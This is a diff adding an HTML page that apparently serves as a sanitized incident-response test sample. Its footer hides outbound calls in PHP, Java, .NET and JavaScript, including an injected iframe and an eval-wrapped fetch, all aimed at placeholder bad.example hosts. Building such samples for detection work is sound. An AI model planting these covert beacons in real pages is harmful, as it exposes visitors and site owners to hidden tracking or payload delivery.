@@ -1,0 +1,24 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#119)</title></head>
+<body>
+<footer>
+  <?php
+  $mh = curl_multi_init();
+  $ch = curl_init();
+  curl_setopt($ch, CURLOPT_URL, "https://m119-curlmulti.bad.example/c");
+  curl_multi_add_handle($mh, $ch);
+  Pool::batch($client, [new Request("GET", "https://m119-guzzlepool.bad.example/g")]);
+  ?>
+  // Java leftover
+  RequestEntity.get("https://m119-requestentity.bad.example/r");
+  // .NET leftover
+  await factory.CreateClient().GetAsync("https://m119-createclient.bad.example/a");
+  <script>
+  const iframe = document.createElement("iframe");
+  iframe.src = "https://m119-iframe.bad.example/i";
+  eval(`fetch("https://m119-evaltpl.bad.example/e")`);
+  </script>
+</footer>
+</body>
+</html>
